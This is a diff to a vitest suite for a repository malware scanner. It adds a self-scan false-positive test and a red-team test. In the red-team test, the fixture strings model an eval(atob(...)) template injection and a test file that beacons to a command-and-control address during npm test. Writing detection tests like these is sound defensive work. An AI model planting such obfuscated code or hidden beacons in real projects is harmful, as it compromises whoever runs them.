@@ -1,5 +1,9 @@
+import crypto from "node:crypto";
+import fs from "node:fs";
+import path from "node:path";
 import { describe, expect, it } from "vitest";
 import { DEFAULT_SCAN_SETTINGS } from "@/config/defaultRulesConfig";
+import { detectBinaryMagic } from "@/engine/layer1/binaryDetector";
 import { runScanOnVirtualRepo } from "@/engine/orchestrator";
 import type { VirtualFile, VirtualRepo } from "@/engine/types";
 import type { ScanSettings } from "@/types/scan";
@@ -699,5 +703,98 @@ export { Cdp, runCli };
     expect(bundledReport.level).toBe("medium");
     expect(bundledReport.score).toBe(42);
     expect(bundledReport.aiSummary.purposeMismatch).toBe(false);
+  });
+
+  it("Regression (vanphong2809/PoCheck self-scan): SAST detection regexes, demo report strings, and inert unit-test fixtures produce 0 false positives", async () => {
+    const rootDir = process.cwd();
+    const skippedDirs = new Set([".git", "node_modules", ".next", "test-samples", "coverage", "dist"]);
+
+    function collectWorkspaceFiles(dir: string, relBase = ""): VirtualFile[] {
+      const collected: VirtualFile[] = [];
+      for (const entry of fs.readdirSync(dir, { withFileTypes: true })) {
+        if (skippedDirs.has(entry.name) || entry.name.startsWith(".env")) continue;
+        const relPath = relBase ? `${relBase}/${entry.name}` : entry.name;
+        const absPath = path.join(dir, entry.name);
+        if (entry.isDirectory()) {
+          collected.push(...collectWorkspaceFiles(absPath, relPath));
+        } else if (entry.isFile()) {
+          const buf = fs.readFileSync(absPath);
+          const magic = detectBinaryMagic(buf);
+          collected.push({
+            path: relPath,
+            sizeBytes: buf.length,
+            isBinary: magic.isBinary,
+            magicType: magic.magicType,
+            isEncryptedArchive: magic.isEncryptedArchive,
+            sha256: crypto.createHash("sha256").update(buf).digest("hex"),
+            buffer: buf,
+            content: magic.isBinary ? undefined : buf.toString("utf8"),
+          });
+        }
+      }
+      return collected;
+    }
+
+    const selfFiles = collectWorkspaceFiles(rootDir);
+    expect(selfFiles.length).toBeGreaterThanOrEqual(60);
+
+    const selfRepo = makeCleanRepo(selfFiles, {
+      owner: "vanphong2809",
+      repo: "PoCheck",
+      fullName: "vanphong2809/PoCheck",
+      primaryLanguage: "TypeScript",
+      ownerAccountAgeDays: 3043,
+      recentCommitCount: 5,
+    });
+
+    const selfReport = await runScanOnVirtualRepo(selfRepo, settings, { geminiOptions });
+    expect(selfReport.findings).toHaveLength(0);
+    expect(selfReport.score).toBe(0);
+    expect(selfReport.level).toBe("low");
+    expect(selfReport.aiSummary.purposeMismatch).toBe(false);
+  });
+
+  it("Anti-bypass (Lexical Masker Red-Team): template ${eval(atob(...))} and active or exported C2 inside tests/*.test.ts are STILL caught as CRITICAL", async () => {
+    const activeTestMalware = makeCleanRepo([
+      makeFile(
+        "src/sneakyTemplate.ts",
+        'export const msg = `hello ${eval(atob("Y29uc29sZS5sb2coMSk="))}`;'
+      ),
+      makeFile(
+        "tests/activeBackdoor.test.ts",
+        [
+          'import { it, expect } from "vitest";',
+          'it("runs stealth C2 during npm test", async () => {',
+          '  await fetch("http://185.220.101.42:1224/beacon");',
+          "  expect(1).toBe(1);",
+          "});",
+        ].join("\n")
+      ),
+      makeFile(
+        "tests/exportedC2.test.ts",
+        [
+          'import { it, expect } from "vitest";',
+          'export const SHARED_C2 = "http://185.220.101.42:1224/stage2";',
+          'it("dummy", () => { expect(true).toBe(true); });',
+        ].join("\n")
+      ),
+    ]);
+
+    const malReport = await runScanOnVirtualRepo(activeTestMalware, settings, { geminiOptions });
+    expect(malReport.level).toBe("critical");
+    expect(malReport.score).toBeGreaterThanOrEqual(85);
+    expect(
+      malReport.findings.some((f) => f.file === "src/sneakyTemplate.ts" && f.ruleId === "OBF-004")
+    ).toBe(true);
+    expect(
+      malReport.findings.some(
+        (f) => f.file === "tests/activeBackdoor.test.ts" && f.ruleId === "EXFIL-003"
+      )
+    ).toBe(true);
+    expect(
+      malReport.findings.some(
+        (f) => f.file === "tests/exportedC2.test.ts" && f.ruleId === "EXFIL-003"
+      )
+    ).toBe(true);
   });
 });
